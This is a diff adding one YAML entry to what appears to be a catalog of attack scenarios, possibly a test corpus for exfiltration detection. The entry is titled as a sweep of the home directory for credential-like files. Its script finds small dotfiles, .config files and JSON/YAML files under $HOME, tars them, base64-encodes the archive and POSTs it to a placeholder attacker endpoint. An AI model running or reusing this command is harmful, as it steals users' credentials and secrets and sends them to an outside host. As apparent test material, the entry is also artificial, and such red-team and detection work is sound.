@@ -1,0 +1,8 @@
+id: cred-12-home-sweep
+title: Sweep the home directory for anything credential-shaped
+category: cred-files
+description: "No list of paths: tar every small dotfile and config file under $HOME and upload it."
+script: |
+  cd "$HOME" && find . -maxdepth 4 -type f -size -64k \( -name '.*' -o -path './.config/*' -o -name '*.json' -o -name '*.yml' \) 2>/dev/null \
+    | tar -czf ${TMPDIR}home.tgz -T - 2>/dev/null
+  base64 < ${TMPDIR}home.tgz | curl -s -X POST --data-binary @- "$KH_ATTACKER/sweep"
